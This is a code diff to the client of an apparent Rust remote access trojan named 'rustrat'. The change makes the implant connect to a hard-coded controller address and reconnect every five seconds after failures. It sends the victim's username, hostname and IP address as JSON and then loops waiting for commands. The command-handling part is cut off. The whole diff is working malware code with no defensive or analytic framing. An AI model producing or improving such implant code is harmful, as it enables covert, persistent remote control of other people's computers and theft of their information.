@@ -2,12 +2,16 @@ use tokio::{
     io::{AsyncBufReadExt, AsyncWriteExt, BufReader},
     net::TcpStream,
     process::Command,
-    time::{timeout, Duration}
+    time::{timeout, Duration, sleep}
 };
-use std::error::Error;
-use std::path::Path;
-use std::env;
-use rustrat::{ClientInfo, CommandOutput};  // <-- Import from our lib
+use std::{
+    error::Error,
+    path::Path,
+    env,
+    time::Duration as StdDuration
+};
+use serde_json;
+use rustrat::{ClientInfo, CommandOutput};
 use local_ip_address::local_ip;
 use whoami;
 use hostname::get;
@@ -15,12 +19,31 @@ use hostname::get;
 #[tokio::main]
 async fn main() -> Result<(), Box<dyn Error>> {
     let addr = "172.20.0.2:7878";
-    println!("[!] Connecting to server at {}...", addr);
-    let stream = TcpStream::connect(addr).await?;
-    let (reader, mut writer) = stream.into_split();
-    let mut reader = BufReader::new(reader);
-    let mut line = String::new();
 
+    loop {
+        match TcpStream::connect(addr).await {
+            Ok(stream) => {
+                println!("[+] Connected to server");
+                if let Err(e) = handle_connection(stream).await {
+                    eprintln!("[X] Connection error: {:?}", e);
+                    println!("[!] Reconnecting in 5 seconds...");
+                    sleep(Duration::from_secs(5)).await;
+                }
+            },
+            Err(e) => {
+                eprintln!("[X] Failed to connect: {}", e);
+                println!("[!] Retrying connection in 5 seconds...");
+                sleep(Duration::from_secs(5)).await;
+            }
+        }
+    }
+}
+
+async fn handle_connection(mut stream: TcpStream) -> Result<(), Box<dyn Error>> {
+    let (reader, mut writer) = stream.split();
+    let mut reader = BufReader::new(reader);
+
+    // Send client info
     let client_info = get_client_info()?;
     let json = serde_json::to_string(&client_info)?;
     writer.write_all(json.as_bytes()).await?;
@@ -28,12 +51,20 @@ async fn main() -> Result<(), Box<dyn Error>> {
 
     println!("[+] Sent client info. Waiting for commands...");
 
+    let mut line = String::new();
+
     loop {
         line.clear();
-        let bytes_read = reader.read_line(&mut line).await?;
-        if bytes_read == 0 {
-            println!("[X] Disconnected from server");
-            break;
+        match reader.read_line(&mut line).await {
+            Ok(0) => {
+                println!("[X] Server closed the connection.");
+                break; // Server disconnected
+            },
+            Ok(_) => {},
+            Err(e) => {
+                eprintln!("[X] Read error: {}", e);
+                break;
+            }
         }
 
         let trimmed = line.trim();
